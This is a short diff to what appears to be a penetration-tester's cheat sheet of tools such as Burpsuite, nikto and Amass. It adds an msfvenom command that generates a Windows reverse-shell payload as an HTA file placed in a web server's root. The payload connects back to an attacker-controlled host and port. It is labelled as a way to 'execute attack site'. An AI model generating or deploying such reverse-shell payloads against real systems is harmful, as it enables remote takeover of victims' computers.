@@ -5,6 +5,10 @@ lfisuite
 1-Burpsuite 
 nikto
 
+execute attack site > .hta
+
+payload > sudo msfvenom -p windows/shell_reverse_tcp LHOST=<attacker-ip> LPORT=<attacker-listener-port> -f hta-psh -o /var/www/html/file.hta
+
 2-Amass
 Active : amass enum -active -d example.com,test.com,target.org
 
